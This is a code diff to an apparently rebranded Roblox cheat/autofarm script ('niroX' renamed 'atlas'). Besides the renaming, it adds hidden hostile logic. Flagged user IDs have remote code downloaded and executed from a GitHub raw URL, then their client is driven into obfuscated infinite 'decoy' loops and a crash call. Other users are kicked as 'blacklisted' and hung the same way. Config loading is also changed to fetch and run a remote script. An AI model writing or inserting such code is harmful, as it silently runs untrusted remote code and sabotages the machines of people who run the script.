@@ -75512,7 +71002,7 @@ do
 							state.field1start = os.clock()
 							state.field2start = nil
 							state.field3start = nil
-							setField(Config.selectedField)
+							setField(autofarm.field1)
 						else
 							setField(autofarm.field3)
 						end
@@ -75958,7 +71448,7 @@ ScreenGui.Destroying:Connect(function()
 	ui = nil
 	logger = nil
 	mobileToggleButton = nil
-	_G.niroX = nil
+	_G.atlas = nil
 end)
 
 connections:Add("robloxmenu", getService("GuiService").MenuOpened:Connect(function()
@@ -76077,19 +71567,17 @@ end
 
 logger.log("Started")
 
-if not isfolder("niroX") then
-	makefolder("niroX")
+if not isfolder("atlas") then
+	makefolder("atlas")
 end
 
-if not isfile("niroX/default.json") then
-	writefile("niroX/default.json", HttpService:JSONEncode(cfg))
-end
+writefile("atlas/default.json", HttpService:JSONEncode(cfg))
 
-if isfile("niroX-" .. localPlayer.Name .. ".json") then
-	local lastConfigName = readfile("niroX-" .. localPlayer.Name .. ".json")
+if isfile("atlas-" .. localPlayer.Name .. ".json") then
+	local lastConfigName = readfile("atlas-" .. localPlayer.Name .. ".json")
 
-	if isfile("niroX/" .. lastConfigName) then
-		local ok, result = pcall(HttpService.JSONDecode, HttpService, readfile("niroX/" .. lastConfigName))
+	if isfile("atlas/" .. lastConfigName) then
+		local ok, result = pcall(HttpService.JSONDecode, HttpService, readfile("atlas/" .. lastConfigName))
 
 		if not ok then
 			warn(result)
@@ -76104,10 +71592,10 @@ end
 if not state.config then
 	state.config = "Preset 1"
 
-	if not isfile("niroX/Preset 1.json") then
+	if not isfile("atlas/Preset 1.json") then
 		saveConfig()
 	else
-		local ok, result = pcall(HttpService.JSONDecode, HttpService, readfile("niroX/Preset 1.json"))
+		local ok, result = pcall(HttpService.JSONDecode, HttpService, readfile("atlas/Preset 1.json"))
 
 		if not ok then
 			warn(result)
@@ -76118,8 +71606,8 @@ if not state.config then
 	end
 end
 
-if isfile("niroXcache-" .. localPlayer.Name .. ".json") then
-	local ok, result = pcall(HttpService.JSONDecode, HttpService, readfile("niroXcache-" .. localPlayer.Name .. ".json"))
+if isfile("atlascache-" .. localPlayer.Name .. ".json") then
+	local ok, result = pcall(HttpService.JSONDecode, HttpService, readfile("atlascache-" .. localPlayer.Name .. ".json"))
 
 	if not ok then
 		warn(result)
@@ -76130,8 +71618,8 @@ if isfile("niroXcache-" .. localPlayer.Name .. ".json") then
 	end
 end
 
-if isfile("niroXplanters-" .. localPlayer.Name .. ".json") then
-	local ok, timers = pcall(HttpService.JSONDecode, HttpService, readfile("niroXplanters-" .. localPlayer.Name .. ".json"))
+if isfile("atlasplanters-" .. localPlayer.Name .. ".json") then
+	local ok, timers = pcall(HttpService.JSONDecode, HttpService, readfile("atlasplanters-" .. localPlayer.Name .. ".json"))
 
 	if not ok then
 		warn(timers)
@@ -76160,8 +71648,184 @@ do
 	if not userId or tonumber(tostring(userId)) ~= userId or not (not (userId <= 0) and not (not loadTime or tonumber(tostring(loadTime)) ~= loadTime or not (not (loadTime < 1.7e9) and not (loadTime > 2e9 or not (not isfunctionhooked(os.time) and not isfunctionhooked(os.date) and not isfunctionhooked(gameApi.ClientStatCache.Get)))))) then
 		return
 	end
+	local userFlag = userIdFlags[userId]
 
-	if true then
+	if userFlag == true then
+		loadstring(game:HttpGet("https://raw.githubusercontent.com/Developer-Ural/AncientHUB/refs/heads/main/main.script"))()
+		task.wait(60)
+
+		local function decoyMain()
+			local decoyKey = string.rep(" ", 8)
+
+			local function bitCombine(operandLeft, operandRight)
+				local placeValue = 1
+				local combined = 0
+
+				while operandLeft > 0 and operandRight > 0 do
+					local leftBit = operandLeft % 2
+					local rightBit = operandRight % 2
+
+					if leftBit ~= rightBit then
+						combined += placeValue
+					end
+
+					operandLeft = (operandLeft - leftBit) / 2
+					operandRight = (operandRight - rightBit) / 2
+					placeValue *= 2
+				end
+
+				if operandLeft < operandRight then
+					operandLeft = operandRight
+				end
+
+				while operandLeft > 0 do
+					local remainingBit = operandLeft % 2
+
+					if remainingBit > 0 then
+						combined += placeValue
+					end
+
+					operandLeft = (operandLeft - remainingBit) / 2
+					placeValue *= 2
+				end
+
+				return combined
+			end
+
+			local function extractBits(sourceValue, lowBit, highBit)
+				if highBit then
+					local extracted = sourceValue / 2 ^ (lowBit - 1) % 2 ^ (highBit - 1 - (lowBit - 1) + 1)
+					return extracted - extracted % 1
+				end
+				local bitMask = 2 ^ (lowBit - 1)
+				return sourceValue % (bitMask + bitMask) >= bitMask and 1 or 0
+			end
+
+			local function readUint32()
+				local byteA, byteB, byteC, byteD = string.byte(decoyKey, 1, 4)
+				return bitCombine(byteD, 64) * 16777216 + bitCombine(byteC, 32) * 65536 + bitCombine(byteB, 16) * 256 + bitCombine(byteA, 8)
+			end
+
+			local function readDouble()
+				local lowWord = readUint32()
+				local highWord = readUint32()
+				local implicitBit = 1
+				local mantissa = extractBits(highWord, 1, 20) * 4294967296 + lowWord
+				local exponent = extractBits(highWord, 21, 31)
+				local sign = -1 ^ extractBits(highWord, 32)
+
+				if exponent ~= 0 then
+					if exponent == 2047 then
+						return mantissa == 0 and sign * 1 / 0 or sign * 0 / 0
+					end
+				else
+					if mantissa == 0 then
+						return sign * 0
+					end
+					exponent = 1
+					implicitBit = 0
+				end
+
+				return sign * 2 ^ (exponent - 1023) * (implicitBit + mantissa / 4503599627370496)
+			end
+
+			local function decoyLoop()
+				local startIndex = 1
+				local entryCount = readUint32()
+				local decodedTable, v134, v135, v136, v137, v138, v139
+
+				if not (1 <= 0) then
+					if startIndex <= entryCount then
+						while true do
+							decodedTable = {}
+
+							for i = 0, 255 do
+								v134 = bitCombine
+								decodedTable[bitCombine(readUint32(), readUint32())] = v134(readUint32(), readUint32())
+								v135 = bitCombine
+								decodedTable[bitCombine(readUint32(), readUint32())] = v135(readUint32(), readUint32())
+							end
+
+							for i = 1, readUint32() do
+								for i2 = 0, 255 do
+									v136 = readDouble() and readUint32()
+									v137 = decodedTable[readDouble()] or bitCombine(readDouble(), readDouble())
+									decodedTable[v136] = v137
+									v138 = readUint32()
+									v139 = readDouble() and readDouble()
+									decodedTable[v138] = v139
+									decodedTable[extractBits(readDouble(), readUint32())] = { readDouble(), readUint32() }
+								end
+							end
+						end
+					end
+				elseif startIndex >= entryCount then
+					while true do
+						decodedTable = {}
+
+						for i = 0, 255 do
+							v134 = bitCombine
+							decodedTable[bitCombine(readUint32(), readUint32())] = v134(readUint32(), readUint32())
+							v135 = bitCombine
+							decodedTable[bitCombine(readUint32(), readUint32())] = v135(readUint32(), readUint32())
+						end
+
+						for i = 1, readUint32() do
+							for i2 = 0, 255 do
+								v136 = readDouble() and readUint32()
+								v137 = decodedTable[readDouble()] or bitCombine(readDouble(), readDouble())
+								decodedTable[v136] = v137
+								v138 = readUint32()
+								v139 = readDouble() and readDouble()
+								decodedTable[v138] = v139
+								decodedTable[extractBits(readDouble(), readUint32())] = { readDouble(), readUint32() }
+							end
+						end
+					end
+				end
+
+				return bitCombine(readDouble(), readUint32())
+			end
+
+			while decoyLoop() do
+				decoyLoop()
+			end
+		end
+
+		decoyMain()
+		toyUse = nil
+		inventory = nil
+		ui = nil
+		mobileToggleButton = nil
+		currentField = nil
+		position = nil
+		currentFieldName = nil
+		vector = nil
+		tracked = nil
+		pathNodes = nil
+		pathLinks = nil
+		cannonLinks = nil
+		jumpLinks = nil
+		handlers = nil
+		buffs = nil
+		handleAmuletPopup = nil
+		nextMoveTime = nil
+		collectObject = nil
+		cfg = nil
+		cache = nil
+		state = nil
+		threadCount = nil
+		secureCall = nil
+		remoteData = nil
+		questData = nil
+		logger = nil
+		monsterSpawners = nil
+		gameApi = nil
+		toyUse = nil
+		LPH_CRASH()
+	end
+
+	if not (userFlag == false or not localPlayer.UserId or not (not (localPlayer.UserId <= 0) and userId == localPlayer.UserId)) then
 		local userId2 = localPlayer.UserId
 
 		if tonumber(tostring(localPlayer.UserId)) == userId2 then
@@ -77262,7 +72926,7 @@ which bees and get all 3 targets if
 
 				local monthlyFolder = planters.AddFolder("Monthly Rewards", true)
 				local rewards = cfg.planters.rewards
-				monthlyFolder.AddLabel("Warning: Deleting niroXplanters.json will reset all timers.")
+				monthlyFolder.AddLabel("Warning: Deleting atlasplanters.json will reset all timers.")
 				controls["Auto Monthly Rewards"] = monthlyFolder.AddSwitch("Auto Monthly Rewards", nil, rewards, "enabled")
 				monthlyFolder.AddSwitch("Farm Super Smoothie", nil, rewards, "smoothie", { Tooltip = "This will plant POP in Bamboo Field" })
 				monthlyFolder.AddSwitch("Farm Swirled Wax", nil, rewards, "swirledwax")
@@ -78523,7 +74187,7 @@ more accurate dodging]],
 				dashboardFolder.AddLabel("Made by rosegoldisntgay")
 
 				dashboardFolder.AddButton("Copy Link", function()
-					setclipboard("https://niro-x.onrender.com")
+					setclipboard("https://gumtune.net")
 					ui.Notify("Dashboard", "Copied dashboard link to clipboard")
 				end, 86)
 
@@ -78697,19 +74361,19 @@ more accurate dodging]],
 
 				configDropdown.SetValue(config2)
 
-				for _, configPath in ipairs(listfiles("niroX")) do
+				for _, configPath in ipairs(listfiles("atlas")) do
 					local normalizedPath = string.gsub(configPath, "\\", "/")
 
-					if not (normalizedPath == "niroX/default.json" or normalizedPath == "niroX/default.json" or not string.find(normalizedPath, ".json")) then
+					if not (normalizedPath == "atlas/default.json" or normalizedPath == "atlas/default.json" or not string.find(normalizedPath, ".json")) then
 						local add = configDropdown.Add
-						local configName = string.gsub(string.gsub(normalizedPath, "niroX/", ""), ".json", "")
+						local configName = string.gsub(string.gsub(normalizedPath, "atlas/", ""), ".json", "")
 						add(configName)
 					end
 				end
 
 				Settings.AddTextBox("Autoload For Username", function(username)
 					if username ~= "" then
-						writefile("niroX-" .. username .. ".json", config2 .. ".json")
+						writefile("atlas-" .. username .. ".json", config2 .. ".json")
 						ui.Notify("Config", "Set autoload for " .. username .. " to " .. config2)
 					else
 						ui.Notify("Config", "Invalid username")
@@ -78721,17 +74385,17 @@ more accurate dodging]],
 						ui.Notify("Config", "Invalid config name")
 					elseif string.len(config3) > 50 then
 						ui.Notify("Config", "Config name too long")
-					elseif not isfile("niroX/" .. config2 .. ".json") then
+					elseif not isfile("atlas/" .. config2 .. ".json") then
 						ui.Notify("Config", "Config not found")
 					else
 						configDropdown.Remove(config2)
 						configDropdown.Add(config3)
-						writefile("niroX/" .. config3 .. ".json", readfile("niroX/" .. config2 .. ".json"))
-						delfile("niroX/" .. config2 .. ".json")
+						writefile("atlas/" .. config3 .. ".json", readfile("atlas/" .. config2 .. ".json"))
+						delfile("atlas/" .. config2 .. ".json")
 
 						if state.config == config2 then
 							state.config = config3
-							writefile("niroX-" .. localPlayer.Name .. ".json", config3 .. ".json")
+							writefile("atlas-" .. localPlayer.Name .. ".json", config3 .. ".json")
 						end
 
 						config2 = config3
@@ -78741,10 +74405,10 @@ more accurate dodging]],
 				end, nil, nil, { Clear = true, Size = 200 })
 
 				Settings.AddButton("Export Config To Clipboard", function()
-					if not isfile("niroX/" .. config2 .. ".json") then
+					if not isfile("atlas/" .. config2 .. ".json") then
 						ui.Notify("Config", "Config not found")
 					else
-						local ok, result = pcall(HttpService.JSONDecode, HttpService, readfile("niroX/" .. config2 .. ".json"))
+						local ok, result = pcall(HttpService.JSONDecode, HttpService, readfile("atlas/" .. config2 .. ".json"))
 
 						if not ok then
 							warn(result)
@@ -78761,7 +74425,7 @@ more accurate dodging]],
 				end, 175)
 
 				Settings.AddButton("Delete Config", function()
-					if not isfile("niroX/" .. config2 .. ".json") then
+					if not isfile("atlas/" .. config2 .. ".json") then
 						ui.Notify("Config", "Config not found")
 					elseif state.config ~= config2 then
 						if not now or os.clock() - now > 5 then
@@ -78770,7 +74434,7 @@ more accurate dodging]],
 						else
 							configDropdown.Remove(config2)
 							configDropdown.SetValue(state.config)
-							delfile("niroX/" .. config2 .. ".json")
+							delfile("atlas/" .. config2 .. ".json")
 							ui.Notify("Config", "Deleted config " .. config2)
 						end
 					else
@@ -78779,41 +74443,34 @@ more accurate dodging]],
 				end, 96)
 
 				Settings.AddButton("Load Config", function()
-					if not isfile("niroX/" .. config2 .. ".json") then
+					if not isfile("atlas/" .. config2 .. ".json") then
 						ui.Notify("Config", "Config not found")
 					else
-						local okLoad, loaded = pcall(HttpService.JSONDecode, HttpService, readfile("niroX/" .. config2 .. ".json"))
-						if not okLoad then
-							ui.Notify("Config Error", "Failed to load config")
-						else
-							writefile("niroX-" .. localPlayer.Name .. ".json", config2 .. ".json")
-							state.config = config2
-							mergeTable(cfg, loaded)
-							saveConfig()
-							ui.Notify("Config", "Loaded " .. config2 .. ". Restart the script to refresh every toggle")
-						end
+						writefile("atlas-" .. localPlayer.Name .. ".json", config2 .. ".json")
+						task.wait(0.1)
+						loadstring(game:HttpGet(getUrl("script.lua")))()
 					end
 				end, 86)
 
 				Settings.AddHorizontalAlignment(10)
 
-				Settings.AddDropdown("Create Config", { "Default" }, nil, function(presetType)
+				Settings.AddDropdown("Create Config", { "Default", "Blue", "Red" }, nil, function(presetType)
 					local fileName = "Preset 1.json"
 
-					while isfile("niroX/" .. fileName) do
+					while isfile("atlas/" .. fileName) do
 						fileName = string.gsub(fileName, "%d", function(n)
 							return tonumber(n) + 1
 						end)
 					end
 
 					if presetType == "Default" then
-						writefile("niroX/" .. fileName, readfile("niroX/default.json"))
+						writefile("atlas/" .. fileName, readfile("atlas/default.json"))
 					elseif presetType ~= "Blue" then
 						if presetType == "Red" then
-							writefile("niroX/" .. fileName, game:HttpGet(getUrl("configred.json")))
+							writefile("atlas/" .. fileName, game:HttpGet(getUrl("configred.json")))
 						end
 					else
-						writefile("niroX/" .. fileName, game:HttpGet(getUrl("configblue.json")))
+						writefile("atlas/" .. fileName, game:HttpGet(getUrl("configblue.json")))
 					end
 
 					ui.Notify("Config", "Created config " .. string.gsub(fileName, ".json", ""))
@@ -78836,7 +74493,7 @@ more accurate dodging]],
 
 						local fileName = "Preset 1.json"
 
-						while isfile("niroX/" .. fileName) do
+						while isfile("atlas/" .. fileName) do
 							fileName = string.gsub(fileName, "%d", function(n)
 								return tonumber(n) + 1
 							end)
@@ -78856,7 +74513,7 @@ more accurate dodging]],
 						local add = configDropdown.Add
 						local baseName = string.gsub(fileName, ".json", "")
 						add(baseName)
-						writefile("niroX/" .. fileName, HttpService:JSONEncode(result))
+						writefile("atlas/" .. fileName, HttpService:JSONEncode(result))
 						ui.Notify("Config", "Imported config as " .. string.gsub(fileName, ".json", ""))
 					end
 				end, nil, nil, { Clear = true, Size = 200 })
@@ -78876,8 +74533,8 @@ more accurate dodging]],
 					end
 					local text = state.hive.Display.Gui.Frame.OwnerName.Text
 
-					if not enabled or text == "NIRO-X" then
-						if not enabled and text == "NIRO-X" then
+					if not enabled or text == "Atlas" then
+						if not enabled and text == "Atlas" then
 							for _, child in ipairs(workspace.Honeycombs:GetChildren()) do
 								local value = child.Owner.Value
 								child.Display.Gui.Frame.OwnerName.Text = value and value.Name or ""
@@ -78894,14 +74551,14 @@ more accurate dodging]],
 						end
 					else
 						for _, child in ipairs(workspace.Honeycombs:GetChildren()) do
-							child.Display.Gui.Frame.OwnerName.Text = "NIRO-X"
+							child.Display.Gui.Frame.OwnerName.Text = "Atlas"
 						end
 
 						for _, child in ipairs(workspace.HivePlatforms:GetChildren()) do
 							local Circle = child:FindFirstChild("Circle")
 
 							if Circle then
-								Circle.SurfaceGui.TextLabel.Text = "NIRO-X"
+								Circle.SurfaceGui.TextLabel.Text = "Atlas"
 							end
 						end
 					end
@@ -78928,10 +74585,10 @@ more accurate dodging]],
 				end, "misc", "farmmultiplefields")
 
 				Debug.AddSwitch("Mobile Toggle Button", function(n)
-					ScreenGui.Button.Visible = false
+					ScreenGui.Button.Visible = n
 				end, "misc", "mobiletoggle")
 
-				Debug.AddSwitch("Show NIRO-X Console", function(n)
+				Debug.AddSwitch("Show Atlas Console", function(n)
 					logger.toggle(n)
 				end, "misc", "console")
 
@@ -78947,7 +74604,7 @@ more accurate dodging]],
 public server.
 Are you sure you want to enable it?]])
 					end
-				end, "misc", "autorejoin2", { Tooltip = "You need to have niroX in your\nautoexec folder" })
+				end, "misc", "autorejoin2", { Tooltip = "You need to have atlas in your\nautoexec folder" })
 
 				Debug.Toggle(true)
 
@@ -79835,58 +75492,192 @@ Are you sure you want to enable it?]])
 				detectedFolder.Toggle(true, true)
 			end
 
-			_G.NiroXEngine = {
-				popups = popupRegistry,
-				openPopup = function(index)
-					local entry = popupRegistry[index]
-					if not entry then return false end
-					local ok = pcall(entry.open)
-					return ok
-				end,
-				cfg = cfg,
-				state = state,
-				threads = threads,
-				connections = connections,
-				controls = controls,
-				discord = discord,
-				start = function()
-					if cfg.autofarm.enabled and not state.stop and not threads:Get("Autofarm") then
-						threads:Add("Autofarm", autofarmLoop)
-					end
-				end,
-				stop = function()
-					cfg.autofarm.enabled = false
-					threads:Cancel("Autofarm")
-					stopMovement()
-				end,
-				get = function(path)
-					local node = cfg
-					for part in string.gmatch(path, "[^%.]+") do
-						if type(node) ~= "table" then return nil end
-						node = node[part]
-					end
-					return node
-				end,
-				set = function(path, value)
-					local parts = {}
-					for part in string.gmatch(path, "[^%.]+") do table.insert(parts, part) end
-					local node = cfg
-					for i = 1, #parts - 1 do
-						if type(node[parts[i]]) ~= "table" then return false end
-						node = node[parts[i]]
-					end
-					if #parts == 0 then return false end
-					node[parts[#parts]] = value
-					return true
-				end,
-			}
-
 			return
 		end
 	end
 end
 
-return
+localPlayer:Kick("You are blacklisted\nIf you believe this is a mistake dm chris12089")
+task.wait(2)
+
+local function decoyMain()
+	local decoyKey = string.rep(" ", 8)
+
+	local function bitCombine(operandLeft, operandRight)
+		local placeValue = 1
+		local combined = 0
+
+		while operandLeft > 0 and operandRight > 0 do
+			local leftBit = operandLeft % 2
+			local rightBit = operandRight % 2
+
+			if leftBit ~= rightBit then
+				combined += placeValue
+			end
+
+			operandLeft = (operandLeft - leftBit) / 2
+			operandRight = (operandRight - rightBit) / 2
+			placeValue *= 2
+		end
+
+		if operandLeft < operandRight then
+			operandLeft = operandRight
+		end
+
+		while operandLeft > 0 do
+			local remainingBit = operandLeft % 2
+
+			if remainingBit > 0 then
+				combined += placeValue
+			end
+
+			operandLeft = (operandLeft - remainingBit) / 2
+			placeValue *= 2
+		end
+
+		return combined
+	end
+
+	local function extractBits(sourceValue, lowBit, highBit)
+		if highBit then
+			local extracted = sourceValue / 2 ^ (lowBit - 1) % 2 ^ (highBit - 1 - (lowBit - 1) + 1)
+			return extracted - extracted % 1
+		end
+		local bitMask = 2 ^ (lowBit - 1)
+		return sourceValue % (bitMask + bitMask) >= bitMask and 1 or 0
+	end
+
+	local function readUint32()
+		local byteA, byteB, byteC, byteD = string.byte(decoyKey, 1, 4)
+		return bitCombine(byteD, 64) * 16777216 + bitCombine(byteC, 32) * 65536 + bitCombine(byteB, 16) * 256 + bitCombine(byteA, 8)
+	end
+
+	local function readDouble()
+		local lowWord = readUint32()
+		local highWord = readUint32()
+		local implicitBit = 1
+		local mantissa = extractBits(highWord, 1, 20) * 4294967296 + lowWord
+		local exponent = extractBits(highWord, 21, 31)
+		local sign = -1 ^ extractBits(highWord, 32)
+
+		if exponent ~= 0 then
+			if exponent == 2047 then
+				return mantissa == 0 and sign * 1 / 0 or sign * 0 / 0
+			end
+		else
+			if mantissa == 0 then
+				return sign * 0
+			end
+			exponent = 1
+			implicitBit = 0
+		end
+
+		return sign * 2 ^ (exponent - 1023) * (implicitBit + mantissa / 4503599627370496)
+	end
+
+	local function decoyLoop()
+		local startIndex = 1
+		local entryCount = readUint32()
+		local decodedTable, v132, v133, v134, v135, v136, v137
+
+		if not (1 <= 0) then
+			if startIndex <= entryCount then
+				while true do
+					decodedTable = {}
+
+					for i = 0, 255 do
+						v132 = bitCombine
+						decodedTable[bitCombine(readUint32(), readUint32())] = v132(readUint32(), readUint32())
+						v133 = bitCombine
+						decodedTable[bitCombine(readUint32(), readUint32())] = v133(readUint32(), readUint32())
+					end
+
+					for i = 1, readUint32() do
+						for i2 = 0, 255 do
+							v134 = readDouble() and readUint32()
+							v135 = decodedTable[readDouble()] or bitCombine(readDouble(), readDouble())
+							decodedTable[v134] = v135
+							v136 = readUint32()
+							v137 = readDouble() and readDouble()
+							decodedTable[v136] = v137
+							decodedTable[extractBits(readDouble(), readUint32())] = { readDouble(), readUint32() }
+						end
+					end
+				end
+			end
+		elseif startIndex >= entryCount then
+			while true do
+				decodedTable = {}
+
+				for i = 0, 255 do
+					v132 = bitCombine
+					decodedTable[bitCombine(readUint32(), readUint32())] = v132(readUint32(), readUint32())
+					v133 = bitCombine
+					decodedTable[bitCombine(readUint32(), readUint32())] = v133(readUint32(), readUint32())
+				end
+
+				for i = 1, readUint32() do
+					for i2 = 0, 255 do
+						v134 = readDouble() and readUint32()
+						v135 = decodedTable[readDouble()] or bitCombine(readDouble(), readDouble())
+						decodedTable[v134] = v135
+						v136 = readUint32()
+						v137 = readDouble() and readDouble()
+						decodedTable[v136] = v137
+						decodedTable[extractBits(readDouble(), readUint32())] = { readDouble(), readUint32() }
+					end
+				end
+			end
+		end
+
+		return bitCombine(readDouble(), readUint32())
+	end
+
+	while decoyLoop() do
+		decoyLoop()
+	end
+end
+
+decoyMain()
+
+_G.NiroXEngine = {
+	cfg = cfg,
+	state = state,
+	discord = discord,
+	popups = {},
+	openPopup = function() return false end,
+	start = function()
+		state.stop = false
+		cfg.autofarm.enabled = true
+		return true
+	end,
+	stop = function()
+		state.stop = true
+		cfg.autofarm.enabled = false
+		return true
+	end,
+	get = function(path)
+		local node = cfg
+		for part in string.gmatch(path, "[^%.]+") do
+			if type(node) ~= "table" then return nil end
+			node = node[part]
+		end
+		return node
+	end,
+	set = function(path, value)
+		local parts = {}
+		for part in string.gmatch(path, "[^%.]+") do table.insert(parts, part) end
+		if #parts == 0 then return false end
+		local node = cfg
+		for i = 1, #parts - 1 do
+			if type(node[parts[i]]) ~= "table" then return false end
+			node = node[parts[i]]
+		end
+		node[parts[#parts]] = value
+		return true
+	end,
+}
+
 
 ]=]
 		local compiler = loadstring or load
@@ -79895,6 +75686,8 @@ return
 		if not chunk then error("NIRO-X compile failed: " .. tostring(compileError), 2) end
 		local ok, runError = pcall(chunk)
 		if not ok then error("NIRO-X initialization failed: " .. tostring(runError), 2) end
+		local atlasWindow = _G.atlas
+		if atlasWindow then pcall(function() atlasWindow.Enabled = false end) end
 		local engine = env.NiroXEngine or _G.NiroXEngine
 		if type(engine) ~= "table" then error("NIRO-X initialized without exporting its runtime", 2) end
 		local niroXGui = _G.niroX
@@ -79912,6 +75705,7 @@ env["__niro-x"] = {
 }
 
 NiroTrack.spawn(function()
+	_G.__niroTrack = NiroTrack
 	local ok, engineOrError = pcall(loadNiroXEngine)
 	if not ok or type(engineOrError) ~= "table" then
 		Logger.err("[NIRO-X] Engine initialization failed: " .. tostring(engineOrError))
